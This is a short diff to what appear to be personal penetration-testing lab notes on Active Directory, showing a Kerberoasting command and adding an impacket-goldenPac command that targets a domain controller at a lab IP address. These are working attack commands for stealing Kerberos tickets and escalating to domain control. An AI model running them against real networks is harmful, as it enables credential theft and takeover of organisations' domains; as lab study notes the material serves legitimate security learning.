@@ -26,6 +26,7 @@ Find out usernames and credentials. Also check for known vulnerabilities to be e
 `impacket-GetUserSPNs domain.com/username:password -dc-ip 10.10.10.179 -request`
 if clock skew too great → ntpdate 10.10.10.179
 
+`impacket-goldenPac -dc-ip 10.10.10.179 -target-ip 10.10.10.179 domain.com/username@sub.domain.com`
 
 ## Bruteforce users
 
